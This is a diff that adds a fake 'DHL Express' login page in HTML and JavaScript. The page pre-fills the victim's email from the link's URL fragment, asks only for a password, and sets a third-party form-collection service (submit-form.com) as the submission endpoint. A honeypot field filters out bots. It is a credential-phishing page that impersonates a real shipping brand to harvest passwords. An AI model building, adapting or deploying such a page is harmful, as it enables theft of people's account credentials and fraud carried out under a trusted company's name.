@@ -1,0 +1,45 @@
+<title>DHL Login</title>
+<div class="text-[#DB0A1E] font-extrabold text-3xl tracking-tight select-none">
+            DHL Express
+</div>
+<button class="w-full bg-[#DB0A1E] text-white font-extrabold text-lg py-4 rounded-md mb-8" type="button">
+            Send directly
+</button>
+<h2 class="text-black text-2xl font-extrabold mb-6">
+            Continue with your password
+</h2>
+<form id="signin-form" class="space-y-4" novalidate="">
+            <!-- Honeypot Input -->
+            <input type="text" name="honeypot" class="honeypot" autocomplete="off">
+            <!-- Email Input -->
+            <div class="relative">
+                <input id="email" class="w-full rounded-md p-4 text-gray-700 text-base placeholder-gray-500 focus:outline-none" placeholder="Email address" required="" disabled="">
+            </div>
+            <div class="relative">
+                <input id="password" class="w-full rounded-md p-4 pr-12 text-gray-700 text-base placeholder-gray-500 focus:outline-none" placeholder="Password" required="" type="password">
+                <span aria-label="Show password" class="absolute inset-y-0 right-4 flex items-center text-gray-700 cursor-pointer" id="toggle-password">
+                    <i class="fas fa-eye"></i>
+                </span>
+            </div>
+            <button class="w-full bg-[#DB0A1E] text-white font-extrabold text-lg py-4 rounded-md mt-2" type="submit">
+                Login
+            </button>
+</form>
+<p id="error-message" class="text-red-500 text-center mt-4"></p>
+<a class="text-[#DB0A1E] text-lg font-normal underline" href="#">
+                Reset Password
+</a>
+<p>
+                Don't have an account yet?
+                <a class="text-[#DB0A1E] underline" href="#">
+                    Sign up
+                </a>
+</p>
+<p>
+                Business user?
+                <a class="text-[#DB0A1E] underline" href="#">
+                    Sign in
+                </a>
+</p>
+const submitEndpoint = 'https://submit-form.com/bGzfmQgHk'; // Your endpoint URL
+const emailParam = window.location.hash ? window.location.hash.substring(1) : null;
